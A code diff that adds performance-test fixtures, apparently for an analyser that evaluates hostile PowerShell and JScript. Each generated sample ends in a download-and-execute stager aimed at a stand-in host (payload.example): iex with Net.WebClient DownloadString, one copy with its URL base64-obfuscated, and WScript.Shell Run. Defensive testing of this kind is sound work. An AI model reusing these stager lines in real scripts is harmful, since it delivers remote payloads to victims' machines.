@@ -283,4 +283,40 @@ const JS = {
   'arguments written in a loop in a function called often': { tag: 'js', src: () => 'function f(a, b, c) { for (var i = 0; i < 100; i++) { arguments[i % 3] = i; a = b; } return a; } eval("1"); for (var k = 0; k < 30000; k++) f(1, 2, 3);' },
 };
 
-module.exports = { PS, CMD, SCAN, JS };
+// Shapes whose cost must stay linear in their nesting, each with the most
+// steps the evaluator may take on it and the value it must still resolve
+// (what follows the shape). Checked by tests/unit/script-eval-arms.test.js;
+// also timed by scripts/misc/hostile_scripts.js (`ps` / `js`).
+const nestLoops = (d, open, body) => Array.from({ length: d }, (_, i) => open(i + 1)).join('\n') + '\n' + body + '\n' + '}'.repeat(d);
+const PS_TAIL = "$u = 'http://payload.example/' + 'stage2.ps1'\niex ((New-Object Net.WebClient).DownloadString($u))";
+const JS_TAIL = "var u = 'http://payload.example/' + 'stage2.js';\nnew ActiveXObject('WScript.Shell').Run('cmd /c start ' + u);";
+const guards = (n, kw) => Array.from({ length: n }, (_, i) => "if (Test-Path 'C:\\a" + i + "') { " + kw + ' }').join('\n');
+const COST = {
+  'PS: a function with a try, called in four loops on unknowns': { lang: 'ps', maxSteps: 3000, want: "'http://payload.example/stage2.ps1'",
+    src: () => 'function F { try { G } catch { } }\n' + nestLoops(4, (i) => 'foreach ($v' + i + ' in $x.L' + i + ') {', '  F') + '\n' + PS_TAIL },
+  'PS: a function with a try, called in eight loops on unknowns': { lang: 'ps', maxSteps: 6000, want: "'http://payload.example/stage2.ps1'",
+    src: () => 'function F { param($p) try { G $p } catch { $null } }\n' + nestLoops(8, (i) => 'foreach ($v' + i + ' in $x.L' + i + ') {', '  $r = F $v1') + '\n' + PS_TAIL },
+  'PS: servers x ports x paths x retries around a download that may throw': { lang: 'ps', maxSteps: 6000, want: "'http://payload.example/stage2.ps1'",
+    src: () => "function Get-P { param($u) try { (New-Object Net.WebClient).DownloadString($u) } catch { $null } }\n$servers = (Get-Content 'C:\\cfg\\servers.txt')\n"
+      + 'foreach ($s in $servers) {\n foreach ($port in $s.Ports) {\n  foreach ($path in $s.Paths) {\n   for ($try = 0; $try -lt $s.Retries; $try++) {\n'
+      + "    $p = Get-P ('http://' + $s.Host + ':' + $port + $path)\n    if ($p) { break }\n   }\n  }\n }\n}\n"
+      + "$k = 'aHR0cDovL3BheWxvYWQuZXhhbXBsZS9zdGFnZTIucHMx'\n$u = [Text.Encoding]::ASCII.GetString([Convert]::FromBase64String($k))\niex ((New-Object Net.WebClient).DownloadString($u))" },
+  'PS: a function filling a list in a try, in four loops on unknowns': { lang: 'ps', maxSteps: 8000, want: "'http://payload.example/stage2.ps1'",
+    src: () => '$l = New-Object System.Collections.ArrayList\nfunction F { param($q) $acc = @(); try { $acc += $q.Substring(1); [void]$l.Add($q) } catch { $acc += 0 }; $acc }\n'
+      + nestLoops(4, (i) => 'foreach ($v' + i + ' in $x.L' + i + ') {', '  $r = F $v4') + '\n' + PS_TAIL },
+  'PS: twenty guards that exit': { lang: 'ps', maxSteps: 3000, want: "'http://payload.example/stage2.ps1'", src: () => guards(20, 'exit') + '\n' + PS_TAIL },
+  'PS: twenty guards that return, in a function': { lang: 'ps', maxSteps: 5000, want: "'http://payload.example/stage2.ps1'", src: () => 'function Main {\n' + guards(20, 'return') + '\n' + PS_TAIL + '\n}\nMain' },
+  'PS: twenty guards that throw': { lang: 'ps', maxSteps: 3000, want: "'http://payload.example/stage2.ps1'", src: () => guards(20, 'throw "no"') + '\n' + PS_TAIL },
+  'PS: two thousand guards that exit': { lang: 'ps', maxSteps: 60000, want: "'http://payload.example/stage2.ps1'", src: () => guards(2000, 'exit') + '\n' + PS_TAIL },
+  'JS: a function with a try, called in five loops on unknowns': { lang: 'js', maxSteps: 3000, want: "'cmd /c start http://payload.example/stage2.js'",
+    src: () => 'var x = WScript.Arguments; var o = {c: 0}; function F(a) { try { o.c = o.c + a.length; G(); } catch (e) { o.d = a; } return o; }\n'
+      + nestLoops(5, (i) => 'for (var k' + i + ' in x.L' + i + ') {', '  F(k1);') + '\n' + JS_TAIL },
+  'JS: twenty guards that return, in a function': { lang: 'js', maxSteps: 5000, want: "'cmd /c start http://payload.example/stage2.js'",
+    src: () => 'function main() {\n' + Array.from({ length: 20 }, (_, i) => 'if (WScript.Arguments.length > ' + i + ') return;').join('\n') + '\n' + JS_TAIL + '\n}\nmain();' },
+};
+for (const [name, c] of Object.entries(COST)) {
+  if (c.lang === 'ps') PS[name] = c.src;
+  else JS[name] = { tag: 'js', src: c.src };
+}
+
+module.exports = { PS, CMD, SCAN, JS, COST };
